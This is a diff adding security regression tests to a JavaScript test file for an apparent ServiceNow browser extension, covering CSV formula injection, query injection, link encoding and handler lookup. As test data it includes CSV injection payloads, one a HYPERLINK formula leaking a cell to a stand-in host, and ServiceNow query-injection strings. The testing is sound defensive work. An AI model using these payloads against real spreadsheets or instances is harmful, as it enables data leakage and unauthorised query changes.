@@ -203,6 +203,32 @@ assert.deepEqual(Array.from(onlyStrings(['Acme', 7, null, '  ', { a: 1 }, 'Beta'
   await assert.rejects(tctx.withTimeout(new Promise(() => {}), 20, 'timed out'), /timed out/, 'A step that never settles must be rejected so the serial queue cannot stall.');
   assert.equal(await tctx.withTimeout(Promise.resolve('ok'), 1000, 'timed out'), 'ok');
 }
+// Version 1.10.3 security regressions (SEC-01 CSV injection, SEC-02 query injection, SEC-03 link encoding, SEC-04 handler lookup).
+{
+  const csvCtx = {};
+  vm.createContext(csvCtx);
+  vm.runInContext(extractFunction(popup, 'csvCell'), csvCtx);
+  for (const payload of ['=1+1', '+SUM(A1)', '-2+3', '@SUM(A1)', '\t=1', '\r=1', '=HYPERLINK("http://example.invalid/?x="&A1,"click")']) {
+    const cell = csvCtx.csvCell(payload);
+    assert(cell.startsWith('"\''), `SEC-01: a CSV cell starting with a formula character must be neutralised (${JSON.stringify(payload)}).`);
+  }
+  assert.equal(csvCtx.csvCell('plain text'), '"plain text"', 'SEC-01: ordinary text must be unchanged.');
+  assert.equal(csvCtx.csvCell('say "hi"'), '"say ""hi"""', 'CSV quoting must still escape double quotes.');
+  assert.equal(csvCtx.csvCell(1767052800000), '"1767052800000"', 'SEC-01: numbers must not gain an apostrophe.');
+  assert.equal(csvCtx.csvCell(null), '""');
+
+  for (const [name, source] of [['background.js', background], ['popup.js', popup]]) {
+    const ctx = {};
+    vm.createContext(ctx);
+    vm.runInContext(extractFunction(source, 'onlyStrings'), ctx);
+    assert.deepEqual(Array.from(ctx.onlyStrings(['Acme', 'x^ORactive=true', '^NQ', 'Beta'])), ['Acme', 'Beta'], `SEC-02: ${name} must drop filter values containing "^" (query-condition separator).`);
+  }
+  assert.match(popup, /The \^ character is not allowed in a company name/, 'SEC-02: the popup must reject "^" when adding a company.');
+  assert.match(popup, /The \^ character is not allowed in an assignment group name/, 'SEC-02: the popup must reject "^" when adding a group.');
+  assert.match(popup, /sysparm_query=number=\$\{encodeURIComponent\(entry\.number\)\}/, 'SEC-03: the incident number must be encoded in the Open-in-ServiceNow link.');
+  assert.doesNotMatch(popup, /sysparm_query=number=\$\{entry\.number\}/, 'SEC-03: an unencoded incident number must not be used in a URL.');
+  assert.match(background, /Object\.hasOwn\(handlers, request\.action\)/, 'SEC-04: runtime message actions must be looked up as own keys only.');
+}
 // Version 1.10.2: every configured incident state must match, not just the first. ServiceNow's "^OR" joins only
 // the single condition right before it, so evaluate the real query with those semantics.
 {
